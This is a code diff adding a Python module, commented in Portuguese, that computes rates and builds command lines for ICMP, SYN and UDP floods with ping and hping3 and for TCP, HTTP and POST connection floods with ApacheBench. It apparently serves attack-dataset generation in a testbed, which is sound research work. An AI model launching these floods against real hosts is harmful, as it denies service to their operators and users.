@@ -1,0 +1,55 @@
+"""Comandos de ataque do v2: a intensidade ι escala a taxa pedida.
+
+ι é relativa à capacidade do gargalo do caminho do atacante até o serviço:
+  * volumétricos (ICMP, UDP): taxa de bits = ι × capacidade, convertida em pps;
+  * SYN: ι × 500 pps (o SYN flood não limita banda; escala a pressão de estado);
+  * TCP / HTTP / POST / STRESS: ι × nº de conexões base do v1 (200/100/100/200).
+Com vários alvos a taxa total é dividida entre eles. A taxa PEDIDA é gravada no
+cenário (`requested`); a ALCANÇADA fica em `delivered_packets` do ground truth,
+e `scripts/smoke_v2.py` mede a razão entre as duas antes da coleta.
+"""
+
+import sys
+
+ATTACK_TYPES = ("ICMP", "SYN", "TCP", "UDP", "HTTP", "POST", "STRESS")
+IOTA_LEVELS = (0.5, 1.0, 2.0, 4.0)
+MAX_PPS = 8000              # teto total de pacotes/s por atacante (limite prático das ferramentas)
+VOLUMETRIC_BYTES = 1400
+SYN_BASE_PPS = 500
+BASE_CONNECTIONS = {"TCP": 200, "HTTP": 100, "POST": 100, "STRESS": 200}
+MAX_CONNECTIONS = 800       # abaixo do limite de descritores de arquivo (1024)
+
+
+def requested(kind, iota, capacity_mbps, victims=1):
+    """Taxa pedida POR ALVO: {'pps': float} ou {'connections': int}."""
+    kind = kind.upper()
+    if kind not in ATTACK_TYPES:
+        raise ValueError(f"Tipos suportados: {', '.join(ATTACK_TYPES)}")
+    victims = max(1, victims)
+    if kind in ("ICMP", "UDP"):
+        pps = iota * capacity_mbps * 1e6 / (8 * VOLUMETRIC_BYTES)
+        return {"pps": max(20.0, min(pps, MAX_PPS) / victims)}
+    if kind == "SYN":
+        return {"pps": max(20.0, min(iota * SYN_BASE_PPS, MAX_PPS) / victims)}
+    total = min(MAX_CONNECTIONS, round(BASE_CONNECTIONS[kind] * iota))
+    return {"connections": max(10, total // victims)}
+
+
+def command(kind, vip, iota, capacity_mbps, victims, tools, body=None):
+    """argv do ataque a `vip`. `tools`: caminho de conn_flood.py; `body`: arquivo do POST."""
+    kind = kind.upper()
+    rate = requested(kind, iota, capacity_mbps, victims)
+    if kind == "ICMP":
+        return ["ping", "-s", str(VOLUMETRIC_BYTES), "-i", f"{1 / rate['pps']:.6f}", "-q", vip]
+    if kind == "SYN":
+        return ["hping3", "-S", "-p", "80", "-i", f"u{int(1e6 / rate['pps'])}", "-q", vip]
+    if kind == "UDP":
+        return ["hping3", "--udp", "-p", "80", "-d", str(VOLUMETRIC_BYTES),
+                "-i", f"u{int(1e6 / rate['pps'])}", vip]
+    n = str(rate["connections"])
+    if kind == "TCP":
+        return [sys.executable, tools, vip, "80", n]
+    base = ["ab", "-q", "-n", "1000000", "-c", n]
+    if kind == "POST":
+        return base + ["-p", str(body), "-T", "application/x-www-form-urlencoded", f"http://{vip}/"]
+    return base + [f"http://{vip}/"]
